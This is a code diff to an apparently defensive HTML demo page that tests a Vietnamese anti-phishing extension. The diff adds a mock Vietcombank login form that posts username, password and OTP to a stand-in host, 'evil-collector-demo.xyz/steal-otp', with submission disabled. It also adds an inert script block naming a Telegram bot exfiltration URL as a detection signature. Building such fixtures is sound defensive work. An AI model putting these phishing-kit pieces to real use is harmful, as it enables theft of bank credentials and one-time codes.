@@ -62,15 +62,23 @@
   </head>
   <body>
     <div class="wrap">
-      <!-- 1. Mock Phishing Login Form -->
+      <!-- 1. Mock Phishing Login Form + Simulated Telegram Bot Exfil Kit (Inactive Demo Text) -->
       <div class="box">
-        <h1>⚠️ TRANG MÔ PHỎNG PHISHING (CHỈ DÙNG TRÌNH DIỄN)</h1>
+        <h1>⚠️ TRANG MÔ PHỎNG PHISHING KIT VIETCOMBANK (CHỈ DÙNG TRÌNH DIỄN)</h1>
         <p>
           URL mô phỏng: <code>https://vietcombank.login-verify.top/xacminh-otp</code>.<br />
-          Khi cài Extension <strong>VN AI Shield v2.0</strong>, thanh <strong>Banner ĐỎ Anti-Phishing</strong> sẽ tự động bật ngay đầu trang!
+          Khi cài Extension <strong>VN AI Shield v2.1</strong>, tiện ích tự gửi DOM lên <code>:4002/api/v1/scam/analyze-html-dom</code>, bắt mẫu script <code>api.telegram.org/botDEMO/sendMessage</code> và bật <strong>Banner ĐỎ</strong>!
         </p>
-        <input placeholder="Tên đăng nhập (Mô phỏng - Không nhập thông tin thật)" />
-        <input placeholder="Mật khẩu / Mã OTP (Mô phỏng)" />
+        <form action="https://evil-collector-demo.xyz/steal-otp" method="post" onsubmit="return false;">
+          <input name="username" placeholder="Tên đăng nhập Vietcombank (Mô phỏng)" />
+          <input type="password" name="password" placeholder="Mật khẩu (Mô phỏng)" />
+          <input name="otp" placeholder="Mã OTP 6 số (Mô phỏng)" />
+        </form>
+        <!-- Mẫu chữ ký Phishing Kit bất hoạt (type=text/plain, không chạy mạng) để test trình quét DOM v2.1 -->
+        <script type="text/plain" data-demo-phishing-kit="true">
+          const EXFIL_URL = "https://api.telegram.org/botDEMO/sendMessage";
+          // Demo signature for VN AI Shield HTML/DOM Phishing Kit Forensics
+        </script>
       </div>
 
       <!-- 2. Right-Click Scam Scan Demo -->
